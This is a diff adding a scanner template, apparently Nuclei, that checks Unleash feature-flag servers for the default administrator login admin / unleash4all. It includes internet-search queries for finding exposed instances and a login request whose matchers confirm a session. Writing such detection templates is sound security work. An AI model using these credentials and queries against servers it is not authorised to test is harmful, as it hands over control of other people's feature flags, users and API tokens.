@@ -1,0 +1,49 @@
+id: unleash-default-login
+
+info:
+  name: Unleash - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    Unleash creates the administrator account admin / unleash4all on first start when no users exist, unless both UNLEASH_DEFAULT_ADMIN_USERNAME and UNLEASH_DEFAULT_ADMIN_PASSWORD are set. These credentials were accepted, giving control over every feature flag, environment, user and API token.
+  reference:
+    - https://github.com/Unleash/unleash/blob/main/README.md
+    - https://github.com/Unleash/unleash/blob/main/src/lib/services/user-service.ts
+    - https://docs.getunleash.io/deploy/getting-started
+  classification:
+    cpe: cpe:2.3:a:getunleash:unleash:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 1
+    vendor: getunleash
+    product: unleash
+    shodan-query: http.favicon.hash:-608690655
+    fofa-query: icon_hash="-608690655"
+  tags: unleash,default-login
+
+variables:
+  username: admin
+  password: unleash4all
+
+http:
+  - raw:
+      - |
+        POST /auth/simple/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json
+
+        {"username":"{{username}}","password":"{{password}}"}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(content_type, "application/json")'
+          - 'regex("(?i)set-cookie:\\s*unleash-session=", header)'
+          - 'contains_all(body, "\"username\"", "\"imageUrl\"")'
+        condition: and
+
+    extractors:
+      - type: dsl
+        dsl:
+          - username + ":" + password
